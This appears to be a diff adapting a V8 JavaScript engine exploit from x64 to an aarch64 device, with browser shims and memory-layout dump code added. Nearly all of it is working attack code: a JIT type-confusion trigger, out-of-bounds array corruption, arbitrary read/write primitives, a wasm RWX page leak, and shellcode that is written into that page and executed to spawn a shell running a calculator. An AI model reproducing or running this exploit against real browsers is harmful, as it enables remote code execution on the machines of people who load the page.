@@ -2,6 +2,7 @@
 // Written for x64 v8 9.1; this device is aarch64 v8 9.0, so the offsets and the
 // shellcode need work. Only the browser shims below are ours.
 var print = (typeof print === 'function') ? print : function () { };
+window.onerror = function (m) { print('30551 ERR ' + m); return false; };
 function utf8ToString(heap, idx) {
   var out = '';
   for (var i = idx; heap[i]; i++) { out += String.fromCharCode(heap[i]); }
@@ -9,8 +10,11 @@ function utf8ToString(heap, idx) {
 }
 
 
-function sleep (time) { 
-    return new Promise((resolve) => setTimeout(resolve, time)); 
+function sleep (time) {
+    // timers do not fire in this receiver; busy-wait instead and resolve on a microtask
+    var t0 = Date.now();
+    while (Date.now() - t0 < time) { }
+    return Promise.resolve();
 }
 
 function gc(){
@@ -117,38 +121,33 @@ setPropertyViaEmbed = (object, value, handler) => {
   embed.remove();
 }
 
-
-// Upstream mutates inside <embed> onload but runs the rest synchronously, so the
-// leaks race the callbacks and only one fires. Here the pair resolves a promise
-// once BOTH callbacks have run, and the body waits for it.
-createCorruptedPair = (value_1, value_2) => new Promise((resolve) => {
-  let done = 0;
-  const settle = () => { if (++done === 2) { resolve([object_1, object_2]); } };
-
-  const object_1 = { __proto__: global_object };
+createCorruptedPair = (value_1, value_2) => {
+  const object_1 = {
+    __proto__: global_object
+  };
   object_1.regular_prop = 1;
 
   setPropertyViaEmbed(object_1, value_2, () => {
-    print('[+]cb1');
+  	console.log("[+]call setPropertyViaEmbed inside!");
     Object.setPrototypeOf(global_object, null);
     object_1.corrupted_prop = value_1;
-    settle();
   });
 
-  const object_2 = { __proto__: global_object };
+  const object_2 = {
+    __proto__: global_object
+  };
   object_2.regular_prop = 1;
+	
 
   setPropertyViaEmbed(object_2, value_2, () => {
-    print('[+]cb2');
     Object.setPrototypeOf(global_object, null);
     object_2.corrupted_prop = value_1;
     object_1.regular_prop = 1.1;
-    settle();
   });
-});
-
+  return [object_1, object_2];
+}
 gc();
-var array = [1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8];
+const array = [1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8];
 array.prop = 1;
 
 //var obj = {x:"1",y:"2"};
@@ -169,158 +168,137 @@ big_arr[1] = 0x1717n;
 //var obj = [13.37,23.23]
 // var obj_arr = [obj];
 console.log("[*]arr & obj_arr");
+const [object_1, object_2] = createCorruptedPair(array, obj);
 
-print('[+]setup-done');
-createCorruptedPair(array, obj).then(function (pair) {
-  const [object_1, object_2] = pair;
+jit1 = (object) => {
+  var res = object.corrupted_prop[0];
+  return res;
+}
 
+jit = (object1, object2, val) => {
+  var res = object1.corrupted_prop[7];
+  object2.corrupted_prop[7] = val;
+  return object2.corrupted_prop[7];
+}
 
-  jit1 = (object) => {
-    var res = object.corrupted_prop[0];
-    return res;
-  }
-
-  jit = (object1, object2, val) => {
-    var res = object1.corrupted_prop[7];
-    object2.corrupted_prop[7] = val;
-    return object2.corrupted_prop[7];
-  }
-
-  for (var i = 0; i < 100000; ++i){
-    jit(object_1,object_1,1.1);
-  }
+for (var i = 0; i < 100000; ++i){
+  jit(object_1,object_1,1.1);
+}
   
-  console.log(object_2.corrupted_prop);
-  console.log(object_2.corrupted_prop[0]);
-  gc();
-  var res = jit(object_1,object_2,i2f(0x1234));
+console.log(object_2.corrupted_prop);
+console.log(object_2.corrupted_prop[0]);
+gc();
+var res = jit(object_1,object_2,i2f(0x1234));
+//hajack the big_arr
+var length_idx = 5;
+var external_idx = 6;
+var base_idx = 7;
+//leak the base and the external pointer
+// AARCH64 LAYOUT DUMP: show the neighbourhood so the indices can be rederived
+for (var di = 0; di < 18; di++) {
+  var dv; try { dv = oob_arr[di]; } catch (e) { dv = -1; }
+  var bits; try { bits = f2i(dv); } catch (e) { bits = 0n; }
+  console.log('[dump] idx=' + di + ' f64=' + hex(bits));
+}
+var length = f2i(oob_arr[length_idx]);
+console.log("[+]The length of bigUint64Arr is : " + hex(length));
+var external_pointer = f2i(oob_arr[external_idx]);
+console.log("[+]The external pointer is : " + hex(external_pointer));
+var base_pointer = f2i(oob_arr[base_idx]);
+console.log("[+]The base pointer is : " + hex(base_pointer));
+var base_high = (base_pointer & 0xffffffff00000000n) / 0x100000000n;
+console.log("[+]The base pointer high is : " + hex(base_high));
+//
+function heap_read(addr)
+{
+  //set base pointer
+  //console.log("[+]addr : " + hex(addr));
+  oob_arr[base_idx] = p64f(base_high,addr-0x8n);
+  var res = big_arr[0];
+  return res;
+}
 
-  // ---- offset dump: find the real slots on this build ----------------------
-  function dumpArr(label, arr, upto) {
-    var parts = [];
-    for (var k = 0; k < upto; k++) {
-      var v;
-      try { v = f2i(arr[k]); } catch (e) { v = 'err'; }
-      parts.push(k + '=' + (typeof v === 'bigint' ? hex(v) : String(v)));
-    }
-    print('dump ' + label + ' ' + parts.join(' '));
-  }
-  print('[+]dump-begin');
-  print('lens corrupt1=' + object_1.corrupted_prop.length +
-        ' corrupt2=' + object_2.corrupted_prop.length +
-        ' oob=' + oob_arr.length + ' big=' + big_arr.length);
-  // read well past each length: a real pointer where a hole should be is the
-  // out-of-bounds window we are looking for.
-  dumpArr('corrupt2', object_2.corrupted_prop, 40);
-  dumpArr('oob', oob_arr, 40);
-  dumpArr('big', big_arr, 8);
-  print('[+]dump-end');
-
-  //hajack the big_arr
-  var length_idx = 5;
-  var external_idx = 6;
-  var base_idx = 7;
-  //leak the base and the external pointer
-  var length = f2i(oob_arr[length_idx]);
-  console.log("[+]The length of bigUint64Arr is : " + hex(length));
-  var external_pointer = f2i(oob_arr[external_idx]);
-  console.log("[+]The external pointer is : " + hex(external_pointer));
-  var base_pointer = f2i(oob_arr[base_idx]);
-  console.log("[+]The base pointer is : " + hex(base_pointer));
-  var base_high = (base_pointer & 0xffffffff00000000n) / 0x100000000n;
-  console.log("[+]The base pointer high is : " + hex(base_high));
-  //
-  function heap_read(addr)
-  {
-    //set base pointer
-    //console.log("[+]addr : " + hex(addr));
-    oob_arr[base_idx] = p64f(base_high,addr-0x8n);
-    var res = big_arr[0];
-    return res;
-  }
-
-  function arb_read(addr)
-  {
-    oob_arr[base_idx] = p64f(base_high,0n);
-    oob_arr[external_idx] = i2f(addr);
-    var res = big_arr[0];
-    return res;
-  }
-
-  function arb_write(addr, payload)
-  {
-    var payload_u64 = ByteToBigIntArray(payload);
-    oob_arr[length_idx] = i2f(payload_u64.length);
-    oob_arr[base_idx] = p64f(base_high,0n);
-    oob_arr[external_idx] = i2f(addr);
-    for(let i = 0; i < payload_u64.length; i++){
-      big_arr[i] = payload_u64[i];
-    }
-  }
-
-
-  var obj_idx = 21;
-
-
-  obj_arr.obj = wasm_function;
-
-  //addressOf(wasm_function);
-  var wasm_function_addr = f2i(oob_arr[obj_idx]) & 0xffffffffn;
-
-  console.log("[+]obj addr : " + hex(wasm_function_addr));
-
-  //%DebugPrint(big_arr);
-
-  oob_arr[base_idx] = p64f(base_high,wasm_function_addr+0xcn-0x8n);
-
-  var shared_info_addr = big_arr[0] & 0xffffffffn ;
-
-  console.log("[+] shared info addr : 0x" + hex(shared_info_addr));
-
-  oob_arr[base_idx] = p64f(base_high,shared_info_addr+0x4n-0x8n);
-
-  var data_addr = big_arr[0] & 0xffffffffn ;
-
-  console.log("[+] data addr : 0x" + hex(data_addr));
-
-  oob_arr[base_idx] = p64f(base_high,data_addr+0x8n-0x8n);
-
-  var instance_addr = big_arr[0] & 0xffffffffn ;
-
-  console.log("[+] instance addr : 0x" + hex(instance_addr));
-
-  oob_arr[base_idx] = p64f(base_high,instance_addr+0x68n-0x8n);
-
-  var wasm_addr = big_arr[0] ;
-
-  console.log("[+] wasm addr : 0x" + hex(wasm_addr));
-
-  // leak target
-
+function arb_read(addr)
+{
   oob_arr[base_idx] = p64f(base_high,0n);
-  oob_arr[external_idx] = i2f(wasm_addr+0x1n);
-  var offset = (big_arr[0]+0x5n) & 0xffffn;
+  oob_arr[external_idx] = i2f(addr);
+  var res = big_arr[0];
+  return res;
+}
 
-
-  console.log("[+]offset : " + hex(offset));
-
-  let shellcode = [0x6a,0x3b,0x58,0x99,0x48,0xbb,0x2f,0x62,0x69,0x6e,0x2f,0x73,0x68,0x00,0x53,0x48,0x89,0xe7,0x68,0x2d,0x63,0x00,0x00,0x48,0x89,0xe6,0x52,0xe8,0x1c,0x00,0x00,0x00,0x44,0x49,0x53,0x50,0x4c,0x41,0x59,0x3d,0x3a,0x30,0x20,0x67,0x6e,0x6f,0x6d,0x65,0x2d,0x63,0x61,0x6c,0x63,0x75,0x6c,0x61,0x74,0x6f,0x72,0x00,0x56,0x57,0x48,0x89,0xe6,0x0f,0x05];
-
-  //alert("xmzyshypnc");
-
-  //let shellcode = [0xcc,0xcc,0xcc,0xcc];
-
-  var payload_u64 = ByteToBigIntArray(shellcode);
+function arb_write(addr, payload)
+{
+  var payload_u64 = ByteToBigIntArray(payload);
   oob_arr[length_idx] = i2f(payload_u64.length);
   oob_arr[base_idx] = p64f(base_high,0n);
-  oob_arr[external_idx] = i2f(wasm_addr);
-
+  oob_arr[external_idx] = i2f(addr);
   for(let i = 0; i < payload_u64.length; i++){
     big_arr[i] = payload_u64[i];
   }
-
-  wasm_function();
-
+}
 
 
-}).catch(function (e) { print('PAIR-FAIL ' + e); });
+var obj_idx = 21;
+
+
+obj_arr.obj = wasm_function;
+
+//addressOf(wasm_function);
+var wasm_function_addr = f2i(oob_arr[obj_idx]) & 0xffffffffn;
+
+console.log("[+]obj addr : " + hex(wasm_function_addr));
+
+//%DebugPrint(big_arr);
+
+oob_arr[base_idx] = p64f(base_high,wasm_function_addr+0xcn-0x8n);
+
+var shared_info_addr = big_arr[0] & 0xffffffffn ;
+
+console.log("[+] shared info addr : 0x" + hex(shared_info_addr));
+
+oob_arr[base_idx] = p64f(base_high,shared_info_addr+0x4n-0x8n);
+
+var data_addr = big_arr[0] & 0xffffffffn ;
+
+console.log("[+] data addr : 0x" + hex(data_addr));
+
+oob_arr[base_idx] = p64f(base_high,data_addr+0x8n-0x8n);
+
+var instance_addr = big_arr[0] & 0xffffffffn ;
+
+console.log("[+] instance addr : 0x" + hex(instance_addr));
+
+oob_arr[base_idx] = p64f(base_high,instance_addr+0x68n-0x8n);
+
+var wasm_addr = big_arr[0] ;
+
+console.log("[+] wasm addr : 0x" + hex(wasm_addr));
+
+// leak target
+
+oob_arr[base_idx] = p64f(base_high,0n);
+oob_arr[external_idx] = i2f(wasm_addr+0x1n);
+var offset = (big_arr[0]+0x5n) & 0xffffn;
+
+
+console.log("[+]offset : " + hex(offset));
+
+let shellcode = [0x6a,0x3b,0x58,0x99,0x48,0xbb,0x2f,0x62,0x69,0x6e,0x2f,0x73,0x68,0x00,0x53,0x48,0x89,0xe7,0x68,0x2d,0x63,0x00,0x00,0x48,0x89,0xe6,0x52,0xe8,0x1c,0x00,0x00,0x00,0x44,0x49,0x53,0x50,0x4c,0x41,0x59,0x3d,0x3a,0x30,0x20,0x67,0x6e,0x6f,0x6d,0x65,0x2d,0x63,0x61,0x6c,0x63,0x75,0x6c,0x61,0x74,0x6f,0x72,0x00,0x56,0x57,0x48,0x89,0xe6,0x0f,0x05];
+
+//alert("xmzyshypnc");
+
+//let shellcode = [0xcc,0xcc,0xcc,0xcc];
+
+var payload_u64 = ByteToBigIntArray(shellcode);
+oob_arr[length_idx] = i2f(payload_u64.length);
+oob_arr[base_idx] = p64f(base_high,0n);
+oob_arr[external_idx] = i2f(wasm_addr);
+
+for(let i = 0; i < payload_u64.length; i++){
+  big_arr[i] = payload_u64[i];
+}
+
+wasm_function();
+
+
+
